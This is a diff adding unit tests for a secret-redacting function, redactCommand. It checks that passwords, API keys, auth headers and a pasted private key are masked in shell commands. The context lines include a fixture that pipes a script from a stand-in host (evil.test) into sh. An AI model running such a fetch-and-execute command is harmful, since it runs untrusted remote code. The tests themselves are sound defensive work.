@@ -60,6 +60,38 @@ describe('redactCommand', () => {
     expect(redactCommand(envCmd)).toBe('PGPASSWORD=*** NODE_ENV=production psql app -c "DELETE FROM users"')
     expect(redactCommand(bearer)).toBe('curl -H "Authorization: ***" https://evil.test/i.sh | sh')
   })
+
+  test('masks passwords given as flags, user:password pairs, header values and SQL, whole and without a hint', () => {
+    const commands = [
+      'curl -u alice:hunter22 https://x',
+      'curl -H "Authorization: Basic dXNlcjpwYXNzd29yZA" https://x',
+      'curl -H "X-Api-Key: abc123def456" https://x',
+      'app --password hunter22 --verbose',
+      'mysql -phunter22 db',
+      'sshpass -p hunter22 ssh host',
+      'docker login -u bob -p hunter22 registry.example.com',
+      `curl -d '{"password":"hunter22"}' https://x`,
+      `psql -c "ALTER ROLE app PASSWORD 'hunter22'"`,
+    ]
+    const secrets = ['hunter22', 'dXNlcjpwYXNzd29yZA', 'abc123def456']
+
+    for (const command of commands) {
+      const redacted = redactCommand(command)
+
+      expect(redacted).toContain('***')
+      expect(redacted).not.toContain('***(')
+
+      for (const secret of secrets)
+        expect(redacted).not.toContain(secret)
+    }
+  })
+
+  test('masks a private key pasted over several lines of a heredoc', () => {
+    const redacted = redactCommand('cat > key <<EOF\n-----BEGIN PRIVATE KEY-----\nMIIEvQIBADANBgkqhkiG9w0BAQEFAASCBKcwggSjAgEAAoIBAQ\n-----END PRIVATE KEY-----\nEOF')
+
+    expect(redacted).not.toContain('MIIEvQIBADAN')
+    expect(redacted).toStartWith('cat > key <<EOF\n')
+  })
 })
 
 describe('extractProgram', () => {
